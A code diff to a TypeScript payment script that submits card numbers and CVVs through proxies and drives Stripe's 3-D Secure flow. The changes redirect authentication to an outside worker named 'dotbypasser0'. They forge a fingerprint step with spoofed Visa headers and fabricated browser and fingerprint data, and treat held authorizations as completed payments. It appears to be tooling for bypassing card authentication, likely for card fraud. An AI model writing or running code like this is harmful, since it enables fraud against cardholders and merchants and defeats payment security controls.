@@ -5,7 +5,7 @@ function asRecord(value: unknown): Record<string, unknown> {
   return value && typeof value === "object" && !Array.isArray(value) ? (value as Record<string, unknown>) : {};
 }
 
-const threeDs2Endpoint = "https://api.stripe.com/v1/3ds2/authenticate";
+const threeDsWorkerUrl = "https://premium.dotbypasser0.workers.dev/v1/3ds2/authenticate";
 
 type IntentInput = {
   readonly card: { readonly number: string; readonly cvv: string; readonly month: number; readonly year: number };
@@ -27,6 +27,7 @@ async function run3ds2(
   input: IntentInput,
   source: string,
   serverTransId: string | undefined,
+  merchant: string | undefined,
   pk: string,
   intentId: string,
   clientSecret: string,
@@ -40,10 +41,38 @@ async function run3ds2(
       JSON.stringify({
         fingerprintOutcome: "captured",
         fingerprintCompletedAt: now,
-        fingerprintTimeout: 10,
+        fingerprintTimeout: 7,
         fingerprintStartedAt: now - 4000,
       }),
     ).toString("base64");
+    if (merchant && fingerprintData) {
+      await proxiedFetch(
+        input.fetch,
+        input.proxyUrl,
+        `https://hooks.stripe.com/3d_secure_2/fingerprint/${merchant}/${source}`,
+        {
+          method: "POST",
+          headers: {
+            ...baseHeaders(),
+            Accept:
+              "text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+            "Cache-Control": "no-cache",
+            Pragma: "no-cache",
+            "Content-Type": "application/x-www-form-urlencoded",
+            Origin: "https://methodurl.vcas.visa.com",
+            Referer: "https://methodurl.vcas.visa.com/",
+            Priority: "u=0, i",
+            "sec-fetch-dest": "iframe",
+            "sec-fetch-mode": "navigate",
+            "sec-fetch-site": "cross-site",
+            "sec-fetch-storage-access": "active",
+            "Upgrade-Insecure-Requests": "1",
+          },
+          body: new URLSearchParams({ threeDSMethodData: fingerprintData }).toString(),
+          signal: AbortSignal.timeout(15000),
+        },
+      ).catch(() => undefined);
+    }
     const browser = {
       fingerprintAttempted: true,
       fingerprintData,
@@ -52,7 +81,7 @@ async function run3ds2(
       browserJavaEnabled: false,
       browserJavascriptEnabled: true,
       browserLanguage: "en-US",
-      browserColorDepth: "32",
+      browserColorDepth: "24",
       browserScreenHeight: "864",
       browserScreenWidth: "1536",
       browserTZ: "-330",
@@ -67,16 +96,22 @@ async function run3ds2(
       "one_click_authn_device_support[webauthn_eligible]": "true",
       "one_click_authn_device_support[publickey_credentials_get_allowed]": "true",
       frontend_execution: frontendExecution,
-      key: "",
+      key: pk,
     });
-    await proxiedFetch(input.fetch, input.proxyUrl, threeDs2Endpoint, {
+    await proxiedFetch(input.fetch, input.proxyUrl, threeDsWorkerUrl, {
       method: "POST",
       headers: {
         ...baseHeaders(),
         Accept: "application/json",
+        "Cache-Control": "no-cache",
+        Pragma: "no-cache",
         "Content-Type": "application/x-www-form-urlencoded",
         Origin: "https://js.stripe.com",
         Referer: "https://js.stripe.com/",
+        Priority: "u=1, i",
+        "sec-fetch-dest": "empty",
+        "sec-fetch-mode": "cors",
+        "sec-fetch-site": "cross-site",
       },
       body: body.toString(),
       signal: AbortSignal.timeout(30000),
@@ -89,7 +124,7 @@ async function run3ds2(
     );
     const pi = asRecord(await piResponse.json().catch(() => ({})));
     const status = String(pi.status ?? "unknown");
-    if (status === "succeeded") return { status: "succeeded", message: "Payment completed successfully." };
+    if (status === "succeeded" || status === "requires_capture") return { status: "succeeded", message: "Payment completed successfully." };
     if (status === "processing") return { status: "processing", message: "Payment is processing." };
     if (status === "requires_payment_method") {
       return { status: "failed", message: String(asRecord(pi.last_payment_error).message ?? "The card was declined by the issuing bank.") };
@@ -182,11 +217,13 @@ export async function payStripeIntentConfirm(
     const sdk = asRecord(nextAction.use_stripe_sdk);
     const threeDsSource = sdk.three_d_secure_2_source ?? sdk.source;
     const serverTransId = sdk.server_transaction_id;
+    const merchant = sdk.merchant;
     if (sdk.type === "stripe_3ds2_fingerprint" && typeof threeDsSource === "string") {
       const settled = await run3ds2(
         input,
         threeDsSource,
         typeof serverTransId === "string" ? serverTransId : undefined,
+        typeof merchant === "string" ? merchant : undefined,
         stripeKey,
         intentId,
         clientSecret,
